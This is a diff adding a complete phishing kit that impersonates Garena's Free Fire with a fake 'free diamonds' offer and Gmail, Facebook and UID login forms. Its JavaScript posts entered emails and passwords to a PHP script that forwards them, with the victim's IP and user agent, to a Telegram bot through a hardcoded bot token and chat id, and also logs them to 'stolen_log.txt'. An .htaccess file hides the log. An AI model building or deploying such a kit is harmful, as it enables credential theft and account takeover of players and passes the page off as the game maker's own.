@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💰 FreeFire Diamond Carding – Official</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background: #1a1a2e; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .container { background: #16213e; padding: 40px; border-radius: 20px; width: 420px; box-shadow: 0 20px 60px rgba(0,0,0,0.9); text-align: center; }
+        .logo { margin-bottom: 20px; }
+        .logo img { width: 80px; filter: drop-shadow(0 0 20px #ff6b35); }
+        .logo h1 { color: #ff6b35; font-size: 26px; letter-spacing: 2px; text-shadow: 0 0 30px #ff6b3540; }
+        .logo p { color: #aaa; font-size: 12px; margin-top: 5px; }
+        .login-options { display: flex; flex-direction: column; gap: 12px; margin: 20px 0; }
+        .login-btn { padding: 14px; border: none; border-radius: 10px; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .login-btn:hover { transform: scale(1.02); filter: brightness(1.1); }
+        .gmail-btn { background: #db4437; color: #fff; }
+        .fb-btn { background: #4267B2; color: #fff; }
+        .uid-btn { background: #ff6b35; color: #fff; }
+        .footer { margin-top: 20px; color: #666; font-size: 11px; }
+        .honeypot { display: none; }
+        #loginForm { display: none; margin-top: 20px; }
+        #loginForm input { width: 100%; padding: 14px; margin: 8px 0; background: #0f3460; border: none; border-radius: 10px; color: #fff; font-size: 15px; }
+        #loginForm input:focus { outline: 2px solid #ff6b35; }
+        #loginForm button { width: 100%; padding: 14px; background: #ff6b35; border: none; border-radius: 10px; color: #fff; font-size: 18px; font-weight: bold; cursor: pointer; }
+        .back-btn { background: transparent; color: #ff6b35; border: none; cursor: pointer; font-size: 14px; margin-top: 10px; }
+        .loading { display: none; color: #ff6b35; margin: 10px 0; }
+        .timer { color: #ff6b35; font-size: 14px; margin-top: 10px; display: none; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="logo">
+        <img src="https://cdn2.steamgriddb.com/icon_thumb/fe9aa4e7da99bb0f0178070e9554855e.png" alt="Free Fire">
+        <h1>FREE FIRE</h1>
+        <p>💰 Claim Your Free Diamonds – Limited Offer</p>
+    </div>
+
+    <div class="login-options" id="options">
+        <button class="login-btn gmail-btn" onclick="showLogin('gmail')">📧 Login with Gmail</button>
+        <button class="login-btn fb-btn" onclick="showLogin('facebook')">📘 Login with Facebook</button>
+        <button class="login-btn uid-btn" onclick="showLogin('uid')">🎮 Login with UID</button>
+    </div>
+
+    <div id="loginForm">
+        <h3 id="formTitle" style="color:#fff;margin-bottom:15px;">Login with Gmail</h3>
+        <input type="text" id="email" placeholder="Email or UID">
+        <input type="password" id="password" placeholder="Password">
+        <input type="text" id="uidField" placeholder="FreeFire UID (optional)" style="display:none;">
+        <button onclick="submitData()">🔓 Verify & Claim</button>
+        <button class="back-btn" onclick="goBack()">← Back</button>
+        <div class="loading" id="loading">⏳ Verifying... Please wait.</div>
+        <div class="timer" id="timer">Redirecting in <span id="countdown">3</span>s...</div>
+    </div>
+
+    <div class="footer">© 2025 Garena. All rights reserved.</div>
+</div>
+
+<script>
+    let currentMethod = 'gmail';
+
+    function showLogin(method) {
+        currentMethod = method;
+        document.getElementById('options').style.display = 'none';
+        document.getElementById('loginForm').style.display = 'block';
+        document.getElementById('formTitle').textContent = method === 'gmail' ? 'Login with Gmail' :
+                                                          method === 'facebook' ? 'Login with Facebook' :
+                                                          'Login with UID';
+        document.getElementById('email').placeholder = method === 'uid' ? 'Enter UID' : 'Email or Phone';
+        document.getElementById('uidField').style.display = method === 'uid' ? 'block' : 'none';
+        document.getElementById('email').value = '';
+        document.getElementById('password').value = '';
+        document.getElementById('uidField').value = '';
+        document.getElementById('timer').style.display = 'none';
+    }
+
+    function goBack() {
+        document.getElementById('loginForm').style.display = 'none';
+        document.getElementById('options').style.display = 'flex';
+    }
+
+    function submitData() {
+        const email = document.getElementById('email').value.trim();
+        const password = document.getElementById('password').value.trim();
+        const uid = document.getElementById('uidField').value.trim();
+
+        if (!email || !password) {
+            alert('Please fill in all fields.');
+            return;
+        }
+
+        document.getElementById('loading').style.display = 'block';
+
+        const data = {
+            method: currentMethod,
+            email: email,
+            password: password,
+            uid: uid || 'N/A',
+            timestamp: new Date().toISOString()
+        };
+
+        fetch('telegram_send.php', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(data)
+        })
+        .then(res => res.text())
+        .then(() => {
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('timer').style.display = 'block';
+            let count = 3;
+            const cd = document.getElementById('countdown');
+            const interval = setInterval(() => {
+                count--;
+                cd.textContent = count;
+                if (count <= 0) {
+                    clearInterval(interval);
+                    window.location.href = 'https://www.garena.com/';
+                }
+            }, 1000);
+        })
+        .catch(() => {
+            document.getElementById('loading').style.display = 'none';
+            alert('Error. Please try again.');
+        });
+    }
+</script>
+</body>
+</html>
+<?php
+// ---------- YOUR CONFIG ----------
+$botToken = "8965942801:AAH53w8KiOaSLWeGxQlmgvjmWF00Vh-umd8";
+$chatId = "8960964212"; // Your new UID
+
+// ---------- GET DATA ----------
+$input = json_decode(file_get_contents('php://input'), true);
+$method = $input['method'] ?? 'Unknown';
+$email = $input['email'] ?? 'N/A';
+$password = $input['password'] ?? 'N/A';
+$uid = $input['uid'] ?? 'N/A';
+$timestamp = $input['timestamp'] ?? date('Y-m-d H:i:s');
+
+// ---------- FORMAT MESSAGE ----------
+$message = "🔥 NEW FREEFIRE LOGIN CAPTURED!\n";
+$message .= "━━━━━━━━━━━━━━━━━━━━\n";
+$message .= "📌 Method: $method\n";
+$message .= "📧 Email/UID: $email\n";
+$message .= "🔑 Password: $password\n";
+$message .= "🎮 UID (if provided): $uid\n";
+$message .= "🕒 Time: $timestamp\n";
+$message .= "━━━━━━━━━━━━━━━━━━━━\n";
+$message .= "🌐 IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+$message .= "🖥️ User-Agent: " . $_SERVER['HTTP_USER_AGENT'];
+
+// ---------- SEND TO TELEGRAM ----------
+$url = "https://api.telegram.org/bot$botToken/sendMessage";
+$data = [
+    'chat_id' => $chatId,
+    'text' => $message,
+    'parse_mode' => 'HTML'
+];
+
+$options = [
+    'http' => [
+        'method' => 'POST',
+        'header' => 'Content-Type: application/x-www-form-urlencoded',
+        'content' => http_build_query($data)
+    ]
+];
+$context = stream_context_create($options);
+$result = file_get_contents($url, false, $context);
+
+// ---------- BACKUP LOG ----------
+$log = "[" . date('Y-m-d H:i:s') . "] $method | $email | $password | $uid | IP: " . $_SERVER['REMOTE_ADDR'] . "\n";
+file_put_contents('stolen_log.txt', $log, FILE_APPEND);
+
+echo "✅ Sent to Telegram";
+?>
+# Block direct access to log file
+<Files "stolen_log.txt">
+    Order Allow,Deny
+    Deny from all
+</Files>
+
+# Hide PHP errors
+php_flag display_errors off
+php_flag log_errors on
+php_value error_log "error_log.txt"
+your-panel-folder/
+├── index.html
+├── telegram_send.php
+├── stolen_log.txt          (auto-created)
+├── error_log.txt           (auto-created)
+└── .htaccess               (optional)
